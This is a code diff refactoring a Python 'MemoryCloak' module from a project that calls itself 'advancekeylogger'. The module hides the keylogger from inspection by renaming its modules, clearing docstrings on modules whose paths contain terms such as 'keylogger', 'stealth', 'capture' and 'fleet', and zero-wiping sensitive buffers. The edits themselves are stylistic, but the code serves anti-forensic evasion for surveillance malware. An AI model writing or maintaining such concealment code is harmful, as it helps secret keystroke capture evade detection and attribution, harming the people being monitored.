@@ -22,11 +22,11 @@ Usage::
     cloak.apply()
     cloak.secure_wipe(some_bytearray)
 """
+
 from __future__ import annotations
 
-import ctypes
+import contextlib
 import logging
-import os
 import sys
 from types import ModuleType
 from typing import Any
@@ -53,9 +53,18 @@ _MODULE_RENAMES: dict[str, str] = {
 
 # Segments in __file__ paths that identify the project
 _IDENTIFIABLE_SEGMENTS = {
-    "advancekeylogger", "keylogger", "capture", "stealth",
-    "biometrics", "profiler", "transport", "crypto",
-    "pipeline", "engine", "fleet", "recording",
+    "advancekeylogger",
+    "keylogger",
+    "capture",
+    "stealth",
+    "biometrics",
+    "profiler",
+    "transport",
+    "crypto",
+    "pipeline",
+    "engine",
+    "fleet",
+    "recording",
 }
 
 
@@ -143,12 +152,11 @@ class MemoryCloak:
             file_attr = getattr(mod, "__file__", "") or ""
             lower_file = file_attr.lower()
             # Only clear docstrings on our own modules
-            if any(seg in lower_file for seg in _IDENTIFIABLE_SEGMENTS) or \
-               any(seg in name.lower() for seg in _IDENTIFIABLE_SEGMENTS):
-                try:
+            if any(seg in lower_file for seg in _IDENTIFIABLE_SEGMENTS) or any(
+                seg in name.lower() for seg in _IDENTIFIABLE_SEGMENTS
+            ):
+                with contextlib.suppress(AttributeError, TypeError):
                     mod.__doc__ = None
-                except (AttributeError, TypeError):
-                    pass
 
     # ── Sensitive data overwrite ─────────────────────────────────────
 
@@ -163,4 +171,3 @@ class MemoryCloak:
             return
         for i in range(len(data)):
             data[i] = 0
-
